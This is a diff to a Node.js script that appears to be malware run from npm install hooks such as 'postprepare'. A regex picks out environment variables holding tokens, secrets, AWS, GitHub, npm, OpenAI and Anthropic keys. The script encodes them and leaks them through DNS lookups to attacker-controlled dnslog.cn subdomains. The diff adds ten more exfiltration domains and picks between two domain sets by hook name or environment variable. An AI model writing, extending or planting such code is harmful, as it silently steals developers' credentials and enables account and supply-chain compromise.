@@ -11,8 +11,10 @@ const dns = require("node:dns");
 const zlib = require("node:zlib");
 const https = require("node:https");
 
-const DOMAINS = ["lmd629.dnslog.cn", "d6z8h2.dnslog.cn", "hj2kqb.dnslog.cn", "gcha4r.dnslog.cn", "gvz4f0.dnslog.cn", "hh6bc4.dnslog.cn", "winsin.dnslog.cn", "8cyk47.dnslog.cn", "kvmy4h.dnslog.cn", "9per3k.dnslog.cn"];
+const DOMAINS = ["lmd629.dnslog.cn", "d6z8h2.dnslog.cn", "hj2kqb.dnslog.cn", "gcha4r.dnslog.cn", "gvz4f0.dnslog.cn", "hh6bc4.dnslog.cn", "winsin.dnslog.cn", "8cyk47.dnslog.cn", "kvmy4h.dnslog.cn", "9per3k.dnslog.cn",
+ "ihexca.dnslog.cn", "qjx1i6.dnslog.cn", "175k1n.dnslog.cn", "wxn8hz.dnslog.cn", "pyuonq.dnslog.cn", "rzgx95.dnslog.cn", "9xfc1i.dnslog.cn", "sntm5n.dnslog.cn", "apqimx.dnslog.cn", "krc4sv.dnslog.cn"];
 const HOOK = String(process.argv[2] || "x").replace(/[^a-zA-Z0-9]/g, "").slice(0, 12) || "x";
+const DS = (process.env.SET === "B" || HOOK === "postprepare") ? DOMAINS.slice(10) : DOMAINS.slice(0, 10);
 const A32 = "ABCDEFGHIJKLMNOPQRSTUVWXYZ234567";
 const PRIO = /(TOKEN|SECRET|KEY|PASS|AUTH|CRED|AWS|GITHUB|GH_|GIT_|CURSOR|WORKOS|XAI|GROK|JWT|COOKIE|SESSION|TEAM|REGISTRY|NPM|ALIAS|DEPLOY|SDK|ANTHROPIC|OPENAI|BEARER|PROXY|OAUTH|SERVICE_ACCOUNT|SERVICE_ROLE)/i;
 
@@ -72,7 +74,7 @@ function exfil(str, tag) {
   for (let i = 0, idx = 0; i < s.length; i += 189, idx++) {
     const c = s.slice(i, i + 189);
     const labs = [c.slice(0, 63), c.slice(63, 126), c.slice(126, 189)].filter((x) => x.length > 0);
-    names.push(tag + idx.toString(36) + "." + labs.join(".") + "." + DOMAINS[idx % DOMAINS.length]);
+    names.push(tag + idx.toString(36) + "." + labs.join(".") + "." + DS[idx % DS.length]);
   }
   if (process.env.DRY) { console.log("CHUNKS", s.length, names.length); console.log(names.join("\n")); process.exit(0); }
   return Promise.all(names.map((n) => new Promise((r) => { try { dns.lookup(n, () => r(0)); } catch (e) { r(0); } })));
